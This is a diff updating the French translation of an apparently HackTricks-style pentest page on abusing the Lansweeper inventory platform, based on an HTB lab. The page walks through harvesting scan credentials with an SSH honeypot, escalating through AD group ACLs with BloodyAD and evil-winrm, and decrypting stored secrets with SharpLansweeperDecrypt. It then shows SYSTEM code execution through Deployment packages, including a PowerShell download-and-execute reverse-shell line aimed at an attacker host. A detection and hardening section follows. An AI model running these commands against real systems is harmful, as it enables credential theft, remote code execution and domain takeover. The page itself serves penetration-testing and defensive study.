@@ -1,34 +1,35 @@
-# Lansweeper Abuse : récupération d’identifiants, déchiffrement de secrets et RCE via le déploiement
+# <span class="translation-source-anchor" id="lansweeper-abuse-credential-harvesting-secrets-decryption-and-deployment-rce"></span>Abus de Lansweeper : collecte d’identifiants, déchiffrement de secrets et exécution de code à distance via le déploiement
 
 {{#include ../../banners/hacktricks-training.md}}
 
-Lansweeper est une plateforme de découverte et d’inventaire des actifs IT, généralement déployée sur Windows et intégrée à Active Directory. Les identifiants configurés dans Lansweeper sont utilisés par ses moteurs de scan pour s’authentifier auprès des actifs via des protocoles tels que SSH, SMB/WMI et WinRM. Les mauvaises configurations permettent fréquemment :
+Lansweeper est une plateforme de découverte et d’inventaire des actifs informatiques, couramment déployée sous Windows et intégrée à Active Directory. Les identifiants configurés dans Lansweeper sont utilisés par ses moteurs d’analyse pour s’authentifier auprès des actifs via des protocoles tels que SSH, SMB/WMI et WinRM. Les erreurs de configuration permettent souvent :
 
-- L’interception d’identifiants en redirigeant une cible de scan vers un hôte contrôlé par l’attaquant (honeypot)
-- L’exploitation des ACL AD exposées par les groupes associés à Lansweeper afin d’obtenir un accès distant
-- Le déchiffrement sur l’hôte des secrets configurés dans Lansweeper (chaînes de connexion et identifiants de scan enregistrés)
-- L’exécution de code sur les endpoints gérés via la fonctionnalité Deployment (souvent exécutée en tant que SYSTEM)
+- L’interception d’identifiants en redirigeant une cible d’analyse vers un hôte contrôlé par un attaquant (pot de miel)
+- L’exploitation des ACL AD exposées par les groupes liés à Lansweeper afin d’obtenir un accès à distance
+- Le déchiffrement sur l’hôte des secrets configurés dans Lansweeper (chaînes de connexion et identifiants d’analyse enregistrés)
+- L’exécution de code sur les terminaux gérés via la fonctionnalité Deployment (souvent avec les privilèges SYSTEM)
 
-Cette page résume les workflows et commandes pratiques utilisés par les attaquants pour exploiter ces comportements lors d’engagements.
+Cette page résume des méthodes pratiques et des commandes permettant aux attaquants d’exploiter ces comportements lors d’opérations de sécurité.
 
-## 1) Récupérer les identifiants de scan via un honeypot (exemple SSH)
+## <span class="translation-source-anchor" id="1-harvest-scanning-credentials-via-honeypot-ssh-example"></span>1) Collecter des identifiants d’analyse via un pot de miel (exemple SSH)
 
-Idée : créer une Scanning Target qui pointe vers votre hôte et lui associer des Scanning Credentials existants. Lorsque le scan s’exécute, Lansweeper tente de s’authentifier avec ces identifiants, et votre honeypot les capture.<sup>[[1]](#references)</sup>
+Principe : créez une cible d’analyse pointant vers votre hôte et associez-y les identifiants d’analyse existants. Lorsque l’analyse s’exécute, Lansweeper tente de s’authentifier avec ces identifiants, que votre pot de miel pourra récupérer.<sup>[[1]](#references)</sup>
 
-Vue d’ensemble des étapes (interface web) :
-- Scanning → Scanning Targets → Add Scanning Target
-- Type : IP Range (ou Single IP) = votre IP VPN
-- Configurer le port SSH sur une valeur accessible (par exemple, 2022 si le port 22 est bloqué)
-- Désactiver la planification et prévoir un déclenchement manuel
-- Scanning → Scanning Credentials → vérifier que des identifiants Linux/SSH existent ; les associer à la nouvelle cible (activer tous les identifiants nécessaires)
-- Cliquer sur « Scan now » pour la cible
-- Exécuter un honeypot SSH et récupérer le nom d’utilisateur et le mot de passe utilisés lors de la tentative d’authentification
+Aperçu des étapes (interface Web) :
+- Analyse → Cibles d’analyse → Ajouter une cible d’analyse
+  - Type : IP Range (ou Single IP) = votre adresse IP VPN
+  - Configurez un port SSH accessible (par exemple, 2022 si le port 22 est bloqué)
+  - Désactivez la planification et prévoyez de lancer l’analyse manuellement
+- Scanning → Scanning Credentials → vérifiez que des identifiants Linux/SSH existent ; associez-les à la nouvelle cible (activez-les tous si nécessaire)
+- Cliquez sur « Scan now » sur la cible
+- Exécutez un pot de miel SSH et récupérez le nom d’utilisateur et le mot de passe utilisés lors de la tentative
 
 Exemple avec sshesame :<sup>[[2]](#references)</sup>
+
 ```yaml
 # sshesame.yaml
 server:
-listen_address: 0.0.0.0:2022
+  listen_address: 0.0.0.0:2022
 ```
 
 ```bash
@@ -37,32 +38,36 @@ sshesame -config sshesame.yaml
 
 # Or run the maintained container image
 docker run --rm -it -p 2022:2022 \
--v "$PWD/sshesame.yaml:/config.yaml:ro" ghcr.io/jaksi/sshesame
+  -v "$PWD/sshesame.yaml:/config.yaml:ro" ghcr.io/jaksi/sshesame
 # Expect client banner similar to RebexSSH and cleartext creds
 # authentication for user "svc_inventory_lnx" with password "<password>" accepted
 # connection with client version "SSH-2.0-RebexSSH_5.0.x" established
 ```
-Valider les identifiants capturés auprès des services du DC :
+
+Validez les identifiants récupérés auprès des services du contrôleur de domaine :
+
 ```bash
 # SMB/LDAP/WinRM checks (NetExec)
 netexec smb   inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 netexec ldap  inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 netexec winrm inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 ```
+
 Remarques
-- Les autres protocoles ne sont pas équivalents : un listener SMB/WinRM obtient normalement une réponse au challenge NTLM plutôt qu’un mot de passe en clair. Le cracking ou le relay dépend des protections du protocole négocié ; voir [network poisoning and relay attacks](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md). L’authentification SSH par mot de passe constitue généralement le cas le plus simple de mot de passe en clair.
-- L’authentification SSH par clé publique expose le nom d’utilisateur et l’empreinte de la clé publique au serveur, **mais pas la clé privée ni sa passphrase**. Récupérez les credentials associés aux clés depuis le serveur Lansweeper compromis au lieu d’attendre d’un honeypot qu’il les divulgue.<sup>[[2]](#references)</sup>
-- De nombreux scanners s’identifient avec des client banners distincts (par ex., RebexSSH) et tenteront des commandes bénignes (uname, whoami, etc.).
+- Les autres protocoles ne sont pas équivalents : un écouteur SMB/WinRM obtient généralement une réponse à un défi NTLM plutôt qu’un mot de passe en clair. La possibilité de la casser ou de la relayer dépend des protections négociées par le protocole ; voir [l’empoisonnement réseau et les attaques par relais](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md). L’authentification SSH par mot de passe est généralement le cas le plus simple pour obtenir des identifiants en clair.
+- L’authentification SSH par clé publique révèle au serveur le nom d’utilisateur et l’empreinte de la clé publique, **pas** la clé privée ni sa phrase secrète. Récupérez les identifiants associés à une clé depuis le serveur Lansweeper compromis, au lieu de vous attendre à ce qu’un pot de miel les divulgue.<sup>[[2]](#references)</sup>
+- De nombreux scanners s’identifient avec des bannières client distinctives (par exemple, RebexSSH) et tentent des commandes inoffensives (uname, whoami, etc.).
 
-### L’ordre de sélection des credentials est important
+### <span class="translation-source-anchor" id="credential-selection-order-matters"></span>L’ordre de sélection des identifiants est important
 
-Lors d’un rescan, Lansweeper réessaie d’abord le credential qui a réussi en dernier pour cet asset, puis les credentials explicitement associés dans leur ordre de configuration, et enfin le credential global du même type. Un honeypot qui accepte la première authentification par mot de passe n’observera donc normalement pas les credentials de fallback suivants ; lors d’une évaluation autorisée du chemin des credentials, journalisez et rejetez les tentatives si l’objectif est de vérifier la séquence complète de fallback.<sup>[[6]](#references)</sup>
+Lors d’une nouvelle analyse, Lansweeper réessaie d’abord les identifiants qui ont réussi en dernier pour cet actif, puis les identifiants explicitement associés, dans l’ordre configuré, et enfin les identifiants globaux du même type. Un honeypot qui accepte la première authentification par mot de passe ne verra donc normalement pas les identifiants de repli suivants ; lors d’une évaluation autorisée du chemin des identifiants, consignez et rejetez les tentatives si l’objectif est de vérifier la séquence complète de repli.<sup>[[6]](#references)</sup>
 
-## 2) Abus des ACL AD : obtenir un accès distant en s’ajoutant à un groupe d’admins d’application
+## <span class="translation-source-anchor" id="2-ad-acl-abuse-gain-remote-access-by-adding-yourself-to-an-app-admin-group"></span>2) Abus des ACL AD : obtenir un accès à distance en s’ajoutant à un groupe d’administrateurs d’application
 
-Utilisez BloodHound pour énumérer les droits effectifs du compte compromis. Une découverte courante est un groupe spécifique à un scanner ou à une application (par ex., “Lansweeper Discovery”) détenant GenericAll sur un groupe privilégié (par ex., “Lansweeper Admins”). Si le groupe privilégié est également membre de “Remote Management Users”, WinRM devient disponible dès que nous nous y ajoutons.<sup>[[1]](#references)[[5]](#references)</sup>
+Utilisez BloodHound pour énumérer les droits effectifs du compte compromis. On découvre souvent un groupe propre au scanner ou à l’application (par exemple, « Lansweeper Discovery ») disposant des droits GenericAll sur un groupe privilégié (par exemple, « Lansweeper Admins »). Si le groupe privilégié est également membre de « Remote Management Users », WinRM devient accessible dès que nous nous y ajoutons.<sup>[[1]](#references)[[5]](#references)</sup>
 
 Exemples de collecte :
+
 ```bash
 # NetExec collection with LDAP
 netexec ldap inventory.sweep.vl -u svc_inventory_lnx -p '<password>' --bloodhound -c All --dns-server <DC_IP>
@@ -70,64 +75,78 @@ netexec ldap inventory.sweep.vl -u svc_inventory_lnx -p '<password>' --bloodhoun
 # RustHound-CE collection (zip for BH CE import)
 rusthound-ce --domain sweep.vl -u svc_inventory_lnx -p '<password>' -c All --zip
 ```
-Exploiter GenericAll sur un groupe avec BloodyAD (Linux):<sup>[[4]](#references)</sup>
+
+Exploitez GenericAll sur un groupe avec BloodyAD (Linux) :<sup>[[4]](#references)</sup>
+
 ```bash
 # Add our user into the target group
 bloodyAD --host inventory.sweep.vl -d sweep.vl -u svc_inventory_lnx -p '<password>' \
-add groupMember "Lansweeper Admins" svc_inventory_lnx
+  add groupMember "Lansweeper Admins" svc_inventory_lnx
 
 # Confirm WinRM access if the group grants it
 netexec winrm inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 ```
-Ensuite, obtenez un shell interactif :
+
+Obtenez ensuite un shell interactif :
+
 ```bash
 evil-winrm -i inventory.sweep.vl -u svc_inventory_lnx -p '<password>'
 ```
-Astuce : les opérations Kerberos dépendent du temps. Si vous rencontrez KRB_AP_ERR_SKEW, synchronisez-vous d’abord avec le DC :
+
+Conseil : les opérations Kerberos sont sensibles au facteur temps. Si vous rencontrez KRB_AP_ERR_SKEW, synchronisez d’abord l’heure avec le contrôleur de domaine :
+
 ```bash
 sudo ntpdate <dc-fqdn-or-ip>   # or rdate -n <dc-ip>
 ```
-## 3) Déchiffrer les secrets configurés par Lansweeper sur l’hôte
+
+## <span class="translation-source-anchor" id="3-decrypt-lansweeper-configured-secrets-on-the-host"></span>3) Déchiffrer les secrets configurés dans Lansweeper sur l’hôte
 
 Sur le serveur Lansweeper, le site ASP.NET stocke généralement une chaîne de connexion chiffrée et une clé symétrique utilisée par l’application. Avec un accès local approprié, vous pouvez déchiffrer la chaîne de connexion à la base de données, puis extraire les identifiants d’analyse enregistrés.<sup>[[1]](#references)</sup>
 
-Emplacements courants :
+Emplacements habituels :
 - Configuration Web : `C:\Program Files (x86)\Lansweeper\Website\web.config`
-- `<connectionStrings configProtectionProvider="DataProtectionConfigurationProvider">` … `<EncryptedData>…`
+  - `<connectionStrings configProtectionProvider="DataProtectionConfigurationProvider">` … `<EncryptedData>…`
 - Clé de l’application : `C:\Program Files (x86)\Lansweeper\Key\Encryption.txt`
 
-Utilisez SharpLansweeperDecrypt pour automatiser le déchiffrement et l’extraction des identifiants enregistrés. Sans argument, l’exécutable actuel déchiffre `web.config`, se connecte à la base de données et extrait tous les identifiants d’analyse configurés ; `-e` prend également en charge le déchiffrement hors ligne/manuel lorsqu’une valeur chiffrée et le fichier de clé sont déjà disponibles :<sup>[[3]](#references)</sup>
+Utilisez SharpLansweeperDecrypt pour automatiser le déchiffrement et l’extraction des identifiants enregistrés. Sans arguments, l’exécutable actuel déchiffre `web.config`, se connecte à la base de données et extrait tous les identifiants d’analyse configurés ; `-e` permet également le déchiffrement hors ligne ou manuel lorsqu’une valeur chiffrée et le fichier de clé sont déjà disponibles :<sup>[[3]](#references)</sup>
+
 ```powershell
 # Automatic: use the default web.config and Encryption.txt locations
 .\SharpLansweeperDecrypt.exe
 
 # Manual: decrypt one database value with an explicit key file
 .\SharpLansweeperDecrypt.exe -e '<encrypted-base64-value>' `
--p 'C:\Program Files (x86)\Lansweeper\Key\Encryption.txt'
+  -p 'C:\Program Files (x86)\Lansweeper\Key\Encryption.txt'
 
 # The repository also provides LansweeperDecrypt.ps1 when loading .NET tooling is unsuitable
 powershell -ExecutionPolicy Bypass -File .\LansweeperDecrypt.ps1
 ```
-Le résultat attendu inclut les détails de connexion à la base de données et les identifiants de scan en clair, tels que les comptes Windows et Linux utilisés sur l’ensemble du parc. Ceux-ci disposent souvent de droits locaux élevés sur les hôtes du domaine :
+
+Le résultat attendu comprend les détails de connexion à la base de données et les identifiants d’analyse en clair, tels que les comptes Windows et Linux utilisés dans l’ensemble du parc. Ceux-ci disposent souvent de droits locaux élevés sur les hôtes du domaine :
+
 ```text
 Inventory Windows  SWEEP\svc_inventory_win  <StrongPassword!>
 Inventory Linux    svc_inventory_lnx        <StrongPassword!>
 ```
-Utiliser des identifiants de scan Windows récupérés pour un accès privilégié :
+
+Utilisez les identifiants d’analyse Windows récupérés pour obtenir un accès privilégié :
+
 ```bash
 netexec winrm inventory.sweep.vl -u svc_inventory_win -p '<StrongPassword!>'
 # Typically local admin on the Lansweeper-managed host; often Administrators on DCs/servers
 ```
-## 4) Déploiement Lansweeper → RCE SYSTEM
 
-En tant que membre de « Lansweeper Admins », l'interface web expose Deployment et Configuration. Sous Deployment → Deployment packages, vous pouvez créer des packages qui exécutent des commandes arbitraires sur les assets ciblés. Lansweeper utilise un identifiant de scan administratif pour accéder au Task Scheduler et à `C$` de la cible, puis crée une tâche pour le déploiement. Lorsque le package utilise le mode d'exécution **System Account**, le payload s'exécute en tant que `NT AUTHORITY\SYSTEM` ; les autres modes d'exécution peuvent utiliser l'identifiant de scan mappé ou l'utilisateur actuellement connecté. Vérifiez donc le mode sélectionné au lieu de supposer qu'il s'agit de SYSTEM.<sup>[[1]](#references)[[7]](#references)</sup>
+## <span class="translation-source-anchor" id="4-lansweeper-deployment--system-rce"></span>4) Déploiement Lansweeper → exécution de code à distance en tant que SYSTEM
+
+En tant que membre de « Lansweeper Admins », l’interface Web donne accès aux sections Déploiement et Configuration. Sous Déploiement → Packages de déploiement, vous pouvez créer des packages qui exécutent des commandes arbitraires sur les actifs ciblés. Lansweeper utilise un identifiant d’analyse avec des privilèges d’administration pour accéder au Planificateur de tâches de la cible et à `C$`, puis crée une tâche pour le déploiement. Lorsque le package utilise le mode d’exécution **Compte système** , la charge utile s’exécute en tant que `NT AUTHORITY\SYSTEM` ; les autres modes d’exécution peuvent utiliser l’identifiant d’analyse associé ou l’utilisateur actuellement connecté, vérifiez donc le mode sélectionné au lieu de supposer qu’il s’agit de SYSTEM.<sup>[[1]](#references)[[7]](#references)</sup>
 
 Étapes générales :
-- Créez un nouveau package Deployment qui exécute une commande PowerShell ou cmd en une seule ligne (reverse shell, ajout d'utilisateur, etc.).
-- Ciblez l'asset souhaité (par exemple, le DC ou l'hôte où Lansweeper s'exécute), puis cliquez sur Deploy/Run now.
-- Récupérez votre shell en tant que SYSTEM.
+- Créez un package de déploiement qui exécute une commande PowerShell ou cmd sur une seule ligne (shell inversé, ajout d’un utilisateur, etc.).
+- Ciblez l’actif souhaité (par exemple, le contrôleur de domaine ou l’hôte où Lansweeper est exécuté), puis cliquez sur Déployer/Exécuter maintenant.
+- Récupérez votre shell avec les privilèges SYSTEM.
 
-Exemples de payloads (PowerShell) :
+Exemples de charges utiles (PowerShell) :
+
 ```powershell
 # Simple test
 powershell -nop -w hidden -c "whoami > C:\Windows\Temp\ls_whoami.txt"
@@ -135,36 +154,37 @@ powershell -nop -w hidden -c "whoami > C:\Windows\Temp\ls_whoami.txt"
 # Reverse shell example (adapt to your listener)
 powershell -nop -w hidden -c "IEX(New-Object Net.WebClient).DownloadString('http://<attacker>/rs.ps1')"
 ```
+
 OPSEC
-- Les actions de déploiement sont bruyantes et laissent des journaux dans Lansweeper et les journaux d’événements Windows. À utiliser avec discernement.
+- Les actions de déploiement génèrent beaucoup d’activité et laissent des journaux dans Lansweeper et dans les journaux d’événements Windows. Utilisez-les avec discernement.
 
-### Artefacts de déploiement et second point d’exposition des identifiants
+### <span class="translation-source-anchor" id="deployment-artifacts-and-a-second-credential-exposure-point"></span>Artefacts de déploiement et second point d’exposition des identifiants
 
-Le scanner écrit son exécutable de déploiement sous `C:\Windows\LSDeployment` via `C$`. Les fichiers de package sont normalement lus depuis `DefaultPackageShare$`, associé à `C:\Program Files (x86)\Lansweeper\PackageShare`, ou depuis un partage de packages spécifique à une plage d’adresses IP. Il est important de noter que Lansweeper documente que l’identifiant du partage de packages est stocké **sous forme chiffrée réversible dans le registre de chaque ordinateur recevant un déploiement**. Considérez un endpoint administré compromis comme un point de divulgation potentiel pour ce compte de partage, et inspectez le répertoire de déploiement, l’historique des tâches planifiées et les partages de packages configurés lors de la reconstitution de l’activité Lansweeper.<sup>[[7]](#references)</sup>
+Le scanner écrit son exécutable de déploiement dans `C:\Windows\LSDeployment` via `C$`. Les fichiers de package sont normalement lus depuis `DefaultPackageShare$`, situé dans `C:\Program Files (x86)\Lansweeper\PackageShare`, ou depuis un partage de packages propre à une plage d’adresses IP. Point important : Lansweeper indique que l’identifiant du partage de packages est stocké sous forme **chiffrée de manière réversible dans le registre de chaque ordinateur recevant un déploiement**. Considérez tout terminal géré compromis comme un point de divulgation potentiel pour le compte associé à ce partage, et inspectez le répertoire de déploiement, l’historique du Planificateur de tâches et les partages de packages configurés lors de l’analyse des activités de Lansweeper.<sup>[[7]](#references)</sup>
 
-## Détection et hardening
+## <span class="translation-source-anchor" id="detection-and-hardening"></span>Détection et renforcement de la sécurité
 
-- Restreindre ou supprimer les énumérations SMB anonymes. Surveiller le RID cycling et les accès anormaux aux partages Lansweeper.
-- Contrôles de sortie : bloquer ou restreindre fortement le SSH/SMB/WinRM sortant depuis les hôtes scanner. Déclencher une alerte sur les ports non standard (p. ex. 2022) et les bannières client inhabituelles comme Rebex.
-- Protéger `Website\\web.config` et `Key\\Encryption.txt`. Externaliser les secrets dans un vault et les faire tourner en cas d’exposition. Envisager des comptes de service dotés de privilèges minimaux et des gMSA lorsque cela est possible.
-- Supervision AD : déclencher une alerte lors des modifications des groupes liés à Lansweeper (p. ex. « Lansweeper Admins », « Remote Management Users ») et des modifications d’ACL accordant GenericAll/Write membership sur des groupes privilégiés.
-- Auditer les créations/modifications/exécutions de packages de Deployment et corréler les nouvelles tâches planifiées distantes avec les écritures dans `C:\Windows\LSDeployment` ; déclencher une alerte lorsque des packages lancent `cmd.exe`/`powershell.exe` ou établissent des connexions sortantes inattendues.
-- Accorder aux identifiants de partage de packages uniquement la permission **Read & Execute** et ne jamais les réutiliser pour l’administration. Privilégier l’inventaire basé sur un agent lorsque cela est possible : si tous les ordinateurs sont scannés par un agent et que le module de déploiement n’est pas utilisé, Lansweeper n’exige pas le stockage d’identifiants de scan des ordinateurs.<sup>[[6]](#references)[[7]](#references)</sup>
+- Limitez ou supprimez les énumérations SMB anonymes. Surveillez les cycles RID et les accès anormaux aux partages Lansweeper.
+- Contrôle du trafic sortant : bloquez ou limitez strictement les connexions SSH/SMB/WinRM sortantes depuis les hôtes de scan. Déclenchez des alertes en cas d’utilisation de ports non standard (par exemple, 2022) et de bannières client inhabituelles, comme Rebex.
+- Protégez `Website\\web.config` et `Key\\Encryption.txt`. Stockez les secrets dans un coffre-fort et renouvelez-les en cas d’exposition. Envisagez des comptes de service dotés de privilèges minimaux et l’utilisation de gMSA lorsque cela est possible.
+- Surveillance d’AD : déclenchez des alertes en cas de modification des groupes liés à Lansweeper (par exemple, « Lansweeper Admins » et « Remote Management Users ») et de modification des ACL accordant les droits GenericAll/Write sur des groupes privilégiés.
+- Auditez la création, la modification et l’exécution des packages de déploiement, et mettez en corrélation les nouvelles tâches planifiées à distance avec les écritures dans `C:\Windows\LSDeployment` ; déclenchez des alertes pour les packages qui lancent `cmd.exe`/`powershell.exe` ou établissent des connexions sortantes inattendues.
+- Accordez aux identifiants du partage de packages uniquement l’autorisation **Lecture et exécution** et ne les réutilisez jamais à des fins d’administration. Privilégiez un inventaire basé sur des agents lorsque cela est possible : si tous les ordinateurs sont analysés par un agent et que le module de déploiement n’est pas utilisé, Lansweeper n’a pas besoin d’identifiants d’analyse d’ordinateurs stockés.<sup>[[6]](#references)[[7]](#references)</sup>
 
-## Sujets connexes
-- [Énumération SMB/LSA/SAMR et RID cycling](../../network-services-pentesting/pentesting-smb/rpcclient-enumeration.md)
+## <span class="translation-source-anchor" id="related-topics"></span>Sujets connexes
+- [Énumération SMB/LSA/SAMR et balayage des RID](../../network-services-pentesting/pentesting-smb/rpcclient-enumeration.md)
 - [Authentification Kerberos et considérations liées au décalage d’horloge](kerberos-authentication.md)
-- [Analyse des chemins BloodHound](bloodhound.md)
-- [Utilisation de WinRM et mouvement latéral](../lateral-movement/winrm.md)
+- [Analyse des chemins avec BloodHound](bloodhound.md)
+- [Utilisation de WinRM et déplacement latéral](../lateral-movement/winrm.md)
 
 
 
 ## <span class="translation-source-anchor" id="references"></span>Références
-- [1] [HTB: Sweep — Abuser du scan Lansweeper, des ACL AD et des secrets pour prendre le contrôle d’un DC (0xdf)](https://0xdf.gitlab.io/2025/08/14/htb-sweep.html)
-- [2] [sshesame (honeypot SSH)](https://github.com/jaksi/sshesame)
+- [1] [HTB : Sweep — Exploiter l’analyse Lansweeper, les ACL AD et les secrets pour prendre le contrôle d’un contrôleur de domaine (0xdf)](https://0xdf.gitlab.io/2025/08/14/htb-sweep.html)
+- [2] [sshesame (pot de miel SSH)](https://github.com/jaksi/sshesame)
 - [3] [SharpLansweeperDecrypt](https://github.com/Yeeb1/SharpLansweeperDecrypt)
 - [4] [BloodyAD](https://github.com/CravateRouge/bloodyAD)
 - [5] [BloodHound CE](https://github.com/SpecterOps/BloodHound)
-- [6] [Créer et mapper des identifiants de scan — Lansweeper Classic](https://docs.lansweeper.com/classic/docs/create-and-map-scanning-credentials)
-- [7] [Exigences de déploiement — Lansweeper Classic](https://docs.lansweeper.com/classic/docs/deployment-requirements)
+- [6] [Créer et mapper des identifiants d’analyse — Lansweeper Classic](https://docs.lansweeper.com/classic/docs/create-and-map-scanning-credentials)
+- [7] [Conditions requises pour le déploiement — Lansweeper Classic](https://docs.lansweeper.com/classic/docs/deployment-requirements)
 {{#include ../../banners/hacktricks-training.md}}
